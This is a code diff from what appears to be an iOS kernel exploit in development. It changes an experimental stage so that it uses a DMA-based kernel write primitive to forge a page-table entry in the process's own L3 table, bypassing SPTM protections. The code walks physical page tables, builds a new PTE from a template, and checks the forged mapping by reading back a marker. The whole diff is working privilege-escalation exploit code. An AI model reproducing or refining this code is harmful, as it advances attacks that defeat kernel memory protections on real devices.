@@ -7946,107 +7946,63 @@ static void Stage3Unpin32Entry(void)
                     PLog(@"F86 pinCpu=%d okpin=%d", pinCpu, okpin);
                     uint64_t pb = pcpu;
                     PLog(@"F86 v68 pagesPtr=%#llx pagesEnd=%#llx", pagesPtr, pagesEnd);
-                    // ---- v84: X = highest-PA page of our own 128MB mmap
-                    // (vm_page near pagesEnd so kmax64 beats refills).  After
-                    // munmap FTE rd=wx=0; q5 modified to q_state=0 (keep high
-                    // bits, set busy) so queue removal skips it; then
-                    // kzero64(+0x38) -> kmax64(+0x38, X) -> immediate fault.
+                    // ---- v86: DIRECT PTE WRITE.  Our L3 page table (vpa[0])
+                    // is FTE type=20 (XNU_PAGE_TABLE); SPTM blocks EL1 CPU
+                    // stores to it, but KRW write is ANE DMA (bypasses EL1
+                    // MMU).  F84 already proved KRW can write type=11 page
+                    // tables; this tries the same on our own L3 table:
+                    //   1) mmap 16KB, write marker, walk its PA
+                    //   2) pick an empty L3 entry + an existing PTE as template
+                    //   3) kmax64(vpa[0]+delta+eidx*8, newPTE)  (entry==0 so
+                    //      max(0,pte)==pte; no race: nobody else touches it)
+                    //   4) read back PTE, then read the VA -> expect marker
                     {
-                        #define F86PG(pa) (pagesPtr + (((pa) >> 14) - (uint64_t)firstPnum) * 0x40ULL)
-                        #define F86PA_OF(vg) (((((vg) - pagesPtr) / 0x40ULL) + (uint64_t)firstPnum) << 14)
-                        #define F86FTE(pa) (0xfffffdf000000000ULL + ((((pa) >> 14) - 0x4001293ULL) * 16ULL))
                         const uint64_t tableMask = 0x0000ffffffffc000ULL;
-                        uint64_t bestPA = 0, bestVG = 0;
-                        const size_t len = 64u << 20;
-                        void *xp = mmap(NULL, len, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
-                        if (xp != MAP_FAILED) {
-                            for (size_t off = 0; off < len; off += 16384)
-                                *(volatile uint64_t *)((char *)xp + off) = 0x4658364D41524B21ULL;
-                            for (int t = 0; t < 4; ++t) {
-                                uint64_t base2 = ((uint64_t)xp & ~0x1ffffffULL) + (uint64_t)t * 0x2000000ULL;
-                                if (base2 >= (uint64_t)xp + len) break;
-                                uint64_t tva = rootVA; int ok = 1;
-                                for (int lvl = 0; lvl < 3; ++lvl) {
-                                    uint64_t idx = (base2 >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
-                                    uint64_t e = 0;
-                                    if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { ok = 0; break; }
-                                    if (lvl < 2) tva = (e & tableMask) + delta;
-                                }
-                                static uint64_t ptes[512];
-                                if (!ok || !RawRead(tva, ptes, sizeof ptes)) continue;
-                                for (int i = 0; i < 512; ++i) {
-                                    uint64_t va_i = base2 + (uint64_t)i * 16384ULL;
-                                    if (va_i < (uint64_t)xp || va_i >= (uint64_t)xp + len) continue;
-                                    uint64_t e = ptes[i];
-                                    if ((e & 3) != 3) continue;
-                                    uint64_t pa = e & tableMask;
-                                    if (pa > bestPA) { bestPA = pa; bestVG = F86PG(pa); }
-                                }
+                        uint64_t tpa = 0;
+                        void *mp = mmap(NULL, 16384, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                        if (mp != MAP_FAILED) {
+                            *(volatile uint64_t *)mp = 0x4658364D41524B21ULL;
+                            uint64_t tva = rootVA; int ok = 1;
+                            for (int lvl = 0; lvl < 3; ++lvl) {
+                                uint64_t idx = (((uint64_t)mp) >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                uint64_t e = 0;
+                                if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { ok = 0; break; }
+                                if (lvl < 2) tva = (e & tableMask) + delta;
+                                else tpa = e & tableMask;
                             }
-                            munmap(xp, len);
+                            if (!ok) tpa = 0;
+                            PLog(@"F86 v86 markerVA=%p tpa=%#llx", mp, tpa);
                         }
-                        uint64_t X = 0, XPA = 0;
-                        if (bestPA) {
-                            // the page may still be tearing down or got reused;
-                            // poll FTE until rd=wx=0 (up to ~200ms)
-                            for (int t = 0; t < 20 && !X; ++t) {
-                                uint64_t fw[2] = {0,0}; RawRead(F86FTE(bestPA), fw, 16);
-                                uint32_t rd = (uint32_t)fw[1], wx = (uint32_t)(fw[1] >> 32);
-                                if (t == 0 || t == 19)
-                                    PLog(@"F86 v84 bestPA=%#llx bestVG=%#llx fte_type=%u rd=%u wx=%u t=%d",
-                                         bestPA, bestVG, (unsigned)((fw[0]>>16)&0xff), rd, wx, t);
-                                if (rd == 0 && wx == 0) { X = bestVG; XPA = bestPA; break; }
-                                usleep(10 * 1000);
-                            }
-                        }
-                        PLog(@"F86 v84 X=%#llx XPA=%#llx pagesEnd=%#llx", X, XPA, pagesEnd);
-                        if (X) {
-                            uint64_t qo[8]; memset(qo, 0, sizeof qo); RawRead(X, qo, 64);
-                            PLog(@"F86 v85 pre q0=%016llx q1=%016llx q2=%016llx q3=%016llx q4=%016llx q5=%016llx q6=%016llx q7=%016llx",
-                                 qo[0], qo[1], qo[2], qo[3], qo[4], qo[5], qo[6], qo[7]);
-                            // v85: do NOT clear q0/q2/q3 blindly (that broke the
-                            // free queue in run545); only clear q0 if it is 0
-                            // (already clean) -- leave links intact otherwise.
-                            uint64_t q5o = qo[5];
-                            uint64_t q5n = (q5o & ~0x00000000000f0000ULL) | 0x0000000100000000ULL | 0x0000000000800000ULL;
-                            krw_kzero64(X + 0x28);
-                            int m5 = krw_kmax64(X + 0x28, q5n);
-                            uint64_t q5v = 0; RawRead(X + 0x28, &q5v, 8);
-                            PLog(@"F86 v84 q5 old=%016llx want=%016llx m=%d new=%016llx", q5o, q5n, m5, q5v);
-                            int hits = 0;
-                            for (int round = 0; round < 6 && !hits; ++round) {
-                                static uint64_t t3[2048];
-                                int fe = -1;
-                                if (RawRead(vpa[0] + delta, t3, sizeof t3))
-                                    for (int i = 8; i < 2040; ++i) if (t3[i] == 0) { fe = i; break; }
-                                if (fe < 0) break;
-                                int z = krw_kzero64(pb + 0x38);
-                                int sok = krw_kmax64(pb + 0x38, X);
-                                volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)fe * 16384ULL);
-                                volatile int faulted = 0;
-                                if (sigsetjmp(g_f86jb, 1) == 0) {
-                                    g_f86jb_ok = 1; fv[0] = 0x7777; g_f86jb_ok = 0; faulted = 1;
-                                } else { g_f86jb_ok = 0; faulted = -1; }
-                                uint64_t s1 = 0; RawRead(pb + 0x38, &s1, 8);
-                                uint64_t pte = 0; RawRead(vpa[0] + delta + (uint64_t)fe * 8, &pte, 8);
-                                uint64_t got = pte & tableMask;
-                                PLog(@"F86 v84 round=%d z=%d sok=%d fault=%d s1=%#llx pte=%016llx got=%#llx HIT=%d",
-                                     round, z, sok, (int)faulted, s1, pte, got, got == XPA);
-                                if (got == XPA) { hits = 1; break; }
-                                static uint64_t tbl2[512];
-                                if (RawRead(vpa[0] + delta, tbl2, sizeof tbl2)) {
-                                    for (int i = 8; i < 512; ++i) {
-                                        if ((tbl2[i] & 3) == 3 && (tbl2[i] & tableMask) == XPA) {
-                                            PLog(@"F86 v84 HIT eidx=%d pte=%016llx", i, tbl2[i]);
-                                            hits = 1; break;
-                                        }
-                                    }
+                        // v86b: the physmap aperture only covers PA below
+                        // ~0x10240000000 (9 GiB, S26 measurement).  Writing via
+                        // delta-window to a higher PA faults in kernel aperture.
+                        const uint64_t APERTURE_LIMIT = 0x10240000000ULL;
+                        PLog(@"F86 v86 vpa0=%#llx above_aperture=%d", vpa[0], vpa[0] >= APERTURE_LIMIT);
+                        if (tpa && vpa[0] < APERTURE_LIMIT) {
+                            static uint64_t tbl[2048];
+                            BOOL okr = RawRead(vpa[0] + delta, tbl, sizeof tbl);
+                            int eidx = -1;
+                            for (int i = 600; i < 2040; ++i) if (tbl[i] == 0) { eidx = i; break; }
+                            uint64_t tmpl = 0;
+                            for (int i = 1; i < 2040; ++i) if ((tbl[i] & 3) == 3) { tmpl = tbl[i]; break; }
+                            PLog(@"F86 v86 okr=%d eidx=%d tmpl=%016llx", okr, eidx, tmpl);
+                            if (eidx > 0 && tmpl) {
+                                uint64_t newPte = (tmpl & ~0x0000ffffffffc000ULL) | (tpa & tableMask);
+                                PLog(@"F86 v86 newPte=%016llx", newPte);
+                                int w = krw_kmax64(vpa[0] + delta + (uint64_t)eidx * 8, newPte);
+                                uint64_t got = 0; RawRead(vpa[0] + delta + (uint64_t)eidx * 8, &got, 8);
+                                PLog(@"F86 v86 kmax=%d pte_back=%016llx match=%d", w, got, got == newPte);
+                                if (got == newPte) {
+                                    volatile uint64_t *fv = (volatile uint64_t *)(base + (uint64_t)eidx * 16384ULL);
+                                    uint64_t v0 = 0;
+                                    if (sigsetjmp(g_f86jb, 1) == 0) { g_f86jb_ok = 1; v0 = fv[0]; g_f86jb_ok = 0; }
+                                    else { g_f86jb_ok = 0; }
+                                    PLog(@"F86 v86 READ va=%p v0=%016llx want=4658364d41524b21 HIT=%d",
+                                         (void *)fv, v0, v0 == 0x4658364D41524B21ULL);
                                 }
-                                if (hits) break;
+                                krw_transport_quiesce(5000);
+                                PLog(@"F86 v86 quiesce done");
                             }
-                            PLog(@"F86 v84 done hits=%d", hits);
-                            krw_transport_quiesce(5000);
-                            PLog(@"F86 v84 quiesce done");
                         }
                     }
                     PLog(@"F86 done");
